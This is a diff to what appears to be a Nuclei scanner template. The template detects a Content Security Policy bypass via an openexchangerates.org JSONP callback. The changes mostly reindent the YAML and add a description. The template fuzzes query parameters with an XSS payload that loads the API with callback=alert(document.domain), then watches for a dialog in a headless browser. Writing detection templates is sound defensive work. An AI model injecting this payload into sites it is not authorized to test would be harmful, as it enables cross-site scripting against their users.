@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,openexchangerates,vuln
 
+  description: The website's Content Security Policy (CSP) can be bypassed via its OpenExchangeRates integration. This allows malicious scripts to run, potentially compromising user data or website integrity. The IT team should review and update the CSP configuration and OpenExchangeRates integration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "openexchangerates.org"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "openexchangerates.org"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: openexchangerates_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: openexchangerates_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://openexchangerates.org/api/latest.json?app_id=4a363014b909486b8f49d967b810a6c3&callback=alert(document.domain)"></script>'
+  payloads:
+    injection:
+    - '<script src="https://openexchangerates.org/api/latest.json?app_id=4a363014b909486b8f49d967b810a6c3&callback=alert(document.domain)"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "openexchangerates_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "openexchangerates_csp_xss == true"
 # digest: 4a0a00473045022100aad13214994b1302b5830aa32fba7302b2c2a11b953c31b608fcb48b70041e2f02200201c70f648c90aa4335fa402aa6db5c6d35e2742a4b4d2e2c79f9baf41b4917:922c64590222798bb761d5b6d8e72950
